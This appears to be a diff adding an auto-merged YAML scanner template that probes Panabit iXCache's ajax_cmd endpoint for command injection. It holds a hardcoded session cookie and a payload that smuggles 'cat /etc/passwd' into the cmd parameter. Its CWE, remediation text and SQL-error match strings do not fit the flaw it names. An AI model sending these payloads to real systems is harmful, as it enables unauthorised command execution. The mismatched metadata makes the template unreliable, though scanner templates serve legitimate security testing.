@@ -1,0 +1,83 @@
+Id:
+VulnIde: 'vuln-Tss-20994'
+Name: 'Panabit iXCache-后台命令执行-ajax_cmd（同结构参数变体合并 x2）'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/cgi-bin/Maintain/ajax_cmd?action=runcmd&cmd=$payload'
+    Headers: |-
+      Cookie: _walkthrough-introduction=0; pauser_1615540522_368691=paonline_admin_73708_16196903931;Path=/
+    Payloads:
+      - 'ixeye%20;cat%20/etc/passwd'
+      - 'ls'
+    PayloadVar: payload
+    Remark: '同 URL 结构多参数变体合并（2 个 payload 枚举，命中即停）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      XPATH syntax error
+      You have an error in your SQL syntax
+      SQL syntax
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      Unclosed quotation mark
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-01756
+      ORA-00933
+      ORA-00936
+      java.sql.SQLException
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '7.5'
+CvssVector: ""
+AffectedProducts: '多参数变体合并模板（成员见合并报告）'
+Description: |-
+  【合并说明】本模板由 2 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /cgi-bin/Maintain/ajax_cmd，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+  【原始成员】
+  - vuln-Tss-0408-2.yaml | Panabit iXCache-后台命令执行-ajax_cmd
+  - vuln-Tss-1093.yaml | 
+  
+  【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+Solution: |-
+  对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  http://wiki.peiqi.tech
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Panabit iXCache-后台命令执行-ajax_cmd（同结构参数变体合并 x2）
+    Description: |
+      【合并说明】本模板由 2 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /cgi-bin/Maintain/ajax_cmd，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+      【原始成员】
+      - vuln-Tss-0408-2.yaml | Panabit iXCache-后台命令执行-ajax_cmd
+      - vuln-Tss-1093.yaml | 
+      
+      【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+      【判定依据】响应体命中 MatchRules 特征组合（见判定规则留痕）即判定存在漏洞。
+    Solution: |
+      对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 多参数变体合并模板
+  en:
+    Name: Merged parameter-variant template (x2)
+    Description: |
+      Merged from 2 corpus templates sharing the same request structure with different parameter values; parameter differences are enumerated via Payloads ($payload), stop on hit.
+    Solution: |
+      Upgrade and harden the affected component.
+    AffectedProducts: ""
